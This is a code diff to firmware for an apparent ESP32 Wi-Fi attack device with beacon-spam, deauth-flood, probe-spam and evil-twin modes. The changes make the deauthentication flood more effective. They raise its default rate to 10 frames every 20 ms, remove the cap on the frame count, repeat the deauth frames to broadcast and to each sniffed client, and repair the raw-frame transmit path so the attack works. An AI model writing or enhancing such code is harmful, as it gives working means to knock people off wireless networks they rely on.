@@ -77,8 +77,9 @@ const Param P_BEACON[]   = {{"Networks", 1, 64, 4, 24, "", nullptr, 0},
                             {"Interval", 20, 500, 10, 50, "ms", nullptr, 0},
                             {"Mode", 0, 2, 1, 0, "", CH(BEACON_MODE)}};
 const Param P_RICK[]     = {{"Interval", 20, 500, 10, 100, "ms", nullptr, 0}};
-const Param P_DEAUTH[]   = {{"Burst", 1, 64, 1, 8, "pkt", nullptr, 0},
-                            {"Interval", 10, 500, 10, 100, "ms", nullptr, 0}};
+// v2 Deauth Flood pacing: 10 copies per target every 20 ms.
+const Param P_DEAUTH[]   = {{"Burst", 1, 64, 1, 10, "pkt", nullptr, 0},
+                            {"Interval", 10, 500, 10, 20, "ms", nullptr, 0}};
 const Param P_PROBE[]    = {{"Names", 1, 100, 5, 40, "", nullptr, 0},
                             {"Interval", 10, 500, 10, 50, "ms", nullptr, 0}};
 const Param P_TWIN[]     = {{"Channel", 1, 14, 1, 6, "", nullptr, 0},
@@ -1121,11 +1122,13 @@ void deauthBurst(int burst, uint8_t reason) {
   const bool wasPromiscuous = sniffRunning();
   if (wasPromiscuous) esp_wifi_set_promiscuous(false);
   int sent = 0;
-  for (int k = 0; k < targetApCount() && sent < burst * 2; ++k) {
+  static const uint8_t bc[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
+  for (int k = 0; k < targetApCount(); ++k) {
     const WifiAp &a = targetAp(k);
     wifiTx::setChannel(a.channel);
-    static const uint8_t bc[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
-    for (int b = 0; b < burst && sent < burst * 2; ++b) {
+    // v2 pacing: blast `burst` copies of the broadcast deauth per target
+    // (10 every 20 ms by default) - a single frame is easy for a client to miss.
+    for (int b = 0; b < burst; ++b) {
       const uint16_t n = wifiTx::buildDeauth(txFrame, sizeof txFrame, a.bssid, bc, reason);
       if (n && (wifiUp ? wifiTx::send(txFrame, n) : wifiTx::sendAp(txFrame, n))) { ++sentCount; ++sent; }
     }
@@ -1135,8 +1138,10 @@ void deauthBurst(int burst, uint8_t reason) {
       const SniffSta &st = sniffStaAt(j);
       if (memcmp(st.ap, a.bssid, 6) != 0) continue;
       if (memcmp(st.mac, a.bssid, 6) == 0) continue;
-      const uint16_t n = wifiTx::buildDeauth(txFrame, sizeof txFrame, a.bssid, st.mac, reason);
-      if (n && (wifiUp ? wifiTx::send(txFrame, n) : wifiTx::sendAp(txFrame, n))) { ++sentCount; ++sent; }
+      for (int b = 0; b < burst; ++b) {
+        const uint16_t n = wifiTx::buildDeauth(txFrame, sizeof txFrame, a.bssid, st.mac, reason);
+        if (n && (wifiUp ? wifiTx::send(txFrame, n) : wifiTx::sendAp(txFrame, n))) { ++sentCount; ++sent; }
+      }
     }
   }
   if (wasPromiscuous) esp_wifi_set_promiscuous(true);
@@ -1965,15 +1970,15 @@ void attackStart() {
       }
       break;
     case 2:
-      // Raw deauth needs the soft-AP interface; a bare station is rejected by
-      // the IDF driver. AP+STA keeps the promiscuous sniffer available too.
+      // Deauth goes out on the station interface (WIFI_IF_STA) exactly like
+      // Skull Breaker v2: WiFi.mode(WIFI_STA) + esp_wifi_80211_tx. (The old
+      // AP+STA path died because sniffStart() below sets WiFi.mode(WIFI_STA),
+      // which shut the soft-AP the frames were being sent on.)
       wifiTx::randomMac(beaconMac);
-      wifiUp = false;
-      if (wifiTx::beginInjectAp(targetApCount() ? targetAp(0).channel : 1)) {
-        if (targetApCount()) {               // tagged, or every scanned AP
-          sniffSetChannel(targetAp(0).channel);
-          sniffStart(false);
-        }
+      if (wifiStart() && targetApCount()) {  // tagged, or every scanned AP
+        sniffSetChannel(targetAp(0).channel);
+        sniffStart(false);                   // passive listener: finds clients
+        sniffSetChannel(targetAp(0).channel);
       }
       break;
     case 4: {
@@ -2104,11 +2109,11 @@ bool attackTick() {
       return true;
     }
     case 2: {
-      const uint32_t iv = (uint32_t)paramFind("nterval", 100);
+      const uint32_t iv = (uint32_t)paramFind("nterval", 20);
       if (now - atkAt < iv) return false;
       atkAt = now;
       sniffPoll();
-      deauthBurst((int)constrain(paramFind("Burst", 8), 1, 64), 2);
+      deauthBurst((int)constrain(paramFind("Burst", 10), 1, 64), 2);
       return true;
     }
     case 3: {
